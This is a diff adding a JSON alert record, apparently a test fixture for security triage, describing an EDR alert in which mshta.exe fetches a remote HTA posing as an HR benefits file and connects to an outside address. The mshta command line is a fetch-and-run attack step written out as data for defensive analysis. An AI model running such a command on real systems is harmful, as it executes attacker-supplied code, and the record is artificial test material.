@@ -1,0 +1,38 @@
+{
+ "alert_id": "HOLD5-01",
+ "title": "mshta opened an HTA from an external address",
+ "source": "EDR",
+ "host": "WS-HR-63",
+ "description": "mshta.exe was started by explorer.exe with a remote URL argument.",
+ "process_events": [
+  {
+   "timestamp": "2026-12-10T08:14:00Z",
+   "pid": 3120,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\abarnes"
+  },
+  {
+   "timestamp": "2026-12-10T08:14:41Z",
+   "pid": 7412,
+   "ppid": 3120,
+   "image": "C:\\Windows\\System32\\mshta.exe",
+   "command_line": "\"C:\\Windows\\System32\\mshta.exe\" http://203.0.113.77/hr/benefits_2027.hta",
+   "user": "CORP\\abarnes"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-12-10T08:14:42Z",
+   "pid": 7412,
+   "src_ip": "10.31.6.63",
+   "dst_ip": "203.0.113.77",
+   "dst_port": 80,
+   "protocol": "tcp",
+   "bytes_out": 420,
+   "bytes_in": 23800,
+   "domain": null
+  }
+ ]
+}
